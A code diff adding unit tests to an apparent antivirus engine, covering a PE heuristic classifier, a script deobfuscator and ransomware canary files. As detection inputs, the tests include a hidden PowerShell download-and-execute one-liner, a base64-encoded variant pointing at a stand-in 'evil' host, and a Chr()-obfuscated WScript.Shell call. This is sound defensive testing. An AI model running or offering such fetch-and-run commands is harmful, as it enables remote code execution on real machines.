@@ -4,9 +4,11 @@ using System.Security.Cryptography;
 using System.Text;
 using System.Text.Json;
 using Manticore.Core;
+using Manticore.Core.Detection;
 using Manticore.Core.Engines;
 using Manticore.Core.Models;
 using Manticore.Core.Signatures;
+using Manticore.Realtime;
 using Manticore.Update;
 using Xunit;
 
@@ -335,4 +337,111 @@ public class DetectionUpgradeTests : IDisposable
         Assert.Throws<ArgumentException>(() => new VirusTotalEngine("k", client, "https://evil.example"));
         Assert.Throws<InvalidOperationException>(() => new VirusTotalEngine("", client));
     }
+}
+
+// ---------- new detection engines: weighted classifier, script deobfuscator, canaries ----------
+
+public class ClassifierAndScriptTests : IDisposable
+{
+    private readonly string _dir = Path.Combine(Path.GetTempPath(), "manticore-tests", Guid.NewGuid().ToString("N"));
+
+    public ClassifierAndScriptTests() => Directory.CreateDirectory(_dir);
+    public void Dispose() { try { Directory.Delete(_dir, true); } catch (IOException) { } }
+
+    [Fact]
+    public void Classifier_BenignPe_ScoresLow()
+    {
+        var v = HeuristicClassifier.Score(MakePe(maxEntropy: 5.2, wx: false, epOutside: false, imphash: "a", suspicious: 0, signed: true));
+        Assert.True(v.Score < 0.2, $"benign PE scored {v.Score}");
+        Assert.Empty(v.Findings);
+    }
+
+    [Fact]
+    public void Classifier_PackedUnsignedPe_CrossesMalicious_WithWeightedFindings()
+    {
+        var v = HeuristicClassifier.Score(MakePe(maxEntropy: 7.5, wx: true, epOutside: true, imphash: null, suspicious: 2, signed: false));
+        Assert.True(v.IsMalicious, $"packed PE scored {v.Score}");
+        Assert.True(v.Score > 0.9, $"expected saturation above 0.9, got {v.Score}");
+        Assert.All(v.Findings, f => Assert.Contains("[0.", f)); // every finding carries its weight
+    }
+
+    [Fact]
+    public void Classifier_NonPe_ReturnsZero()
+    {
+        var v = HeuristicClassifier.Score(PeAnalysis.NotPe);
+        Assert.Equal(0, v.Score);
+        Assert.False(v.IsSuspicious);
+    }
+
+    [Fact]
+    public void Script_PowerShellDownloader_IsCaught()
+    {
+        var ps = "powershell -nop -w hidden -c iex((New-Object Net.WebClient).DownloadString('http://x/a.ps1'))";
+        var r = ScriptDeobfuscator.Inspect(Encoding.UTF8.GetBytes(ps));
+        Assert.True(r.IsMalicious);
+        Assert.Contains(r.Findings, f => f.Marker.Contains("downloader"));
+        Assert.Contains(r.Findings, f => f.Marker.Contains("hidden"));
+    }
+
+    [Fact]
+    public void Script_Base64EncodedCommand_IsDecodedAndCaught()
+    {
+        const string inner = "iex((New-Object Net.WebClient).DownloadString('http://evil/x'))";
+        var ps = $"powershell -EncodedCommand {Convert.ToBase64String(Encoding.UTF8.GetBytes(inner))}";
+        var r = ScriptDeobfuscator.Inspect(Encoding.UTF8.GetBytes(ps));
+        Assert.True(r.IsMalicious, "encoded downloader must be flagged after decode");
+        Assert.True(r.LayersDecoded >= 1, "at least one layer must be decoded");
+        Assert.Contains(r.Findings, f => f.Layer >= 1 && f.Marker.Contains("downloader"));
+    }
+
+    [Fact]
+    public void Script_CharCodeChain_IsDecodedAndCaught()
+    {
+        var chain = string.Join("&", "WScript.Shell".Select(c => $"Chr({(int)c})"));
+        var r = ScriptDeobfuscator.Inspect(Encoding.UTF8.GetBytes($"var s = {chain}; run(s);"));
+        Assert.True(r.IsMalicious);
+        Assert.Contains(r.Findings, f => f.Layer >= 1 && f.Marker.Contains("script shell"));
+    }
+
+    [Fact]
+    public void Script_BenignText_IsClean()
+    {
+        const string doc = "The quarterly report lists revenue by region. See the shared drive for details.";
+        Assert.False(ScriptDeobfuscator.Inspect(Encoding.UTF8.GetBytes(doc)).IsMalicious);
+    }
+
+    [Fact]
+    public void LooksLikeScript_FiltersBinary()
+    {
+        Assert.False(ScriptDeobfuscator.LooksLikeScript(new byte[] { 0x4D, 0x5A, 0x90, 0x00, 0x01, 0x00, 0x02, 0x00 }));
+        Assert.True(ScriptDeobfuscator.LooksLikeScript(Encoding.UTF8.GetBytes("powershell -nop -c 'x'")));
+    }
+
+    [Fact]
+    public void Canary_Deploys_StableName_AndDetectsTouches()
+    {
+        var path = RansomwareCanary.Deploy(_dir);
+        Assert.NotNull(path);
+        Assert.True(File.Exists(path));
+        Assert.True(RansomwareCanary.IsCanaryPath(path!));
+        Assert.Equal(path, RansomwareCanary.Deploy(_dir)); // idempotent, same name per root
+        Assert.NotEqual(path, RansomwareCanary.Deploy(Path.Combine(_dir, "sub")));
+        Assert.False(RansomwareCanary.IsCanaryPath(Path.Combine(_dir, "report.docx")));
+
+        // our own deploy write is suppressed; a later write is not
+        Assert.True(RansomwareCanary.IsSelfWrite(path!, DateTimeOffset.UtcNow));
+        Assert.False(RansomwareCanary.IsSelfWrite(path!, DateTimeOffset.UtcNow.AddMinutes(-5)));
+        Assert.False(RansomwareCanary.IsSelfWrite(Path.Combine(_dir, "report.docx"), DateTimeOffset.UtcNow));
+
+        var threat = RansomwareCanary.ThreatFor(path!);
+        Assert.Equal("Ransomware.CanaryTriggered", threat.ThreatName);
+        Assert.Equal(ThreatSeverity.Critical, threat.Severity);
+    }
+
+    private static PeAnalysis MakePe(double maxEntropy, bool wx, bool epOutside,
+        string? imphash, int suspicious, bool signed) => new(
+        IsPe: true, Imphash: imphash, HasAuthenticode: signed, MaxSectionEntropy: maxEntropy,
+        EntryPointOutsideSections: epOutside, HasWritableExecutableSection: wx,
+        SuspiciousImports: Enumerable.Range(0, suspicious).Select(i => $"set{i}: a, b, c").ToList(),
+        SectionCount: 3);
 }
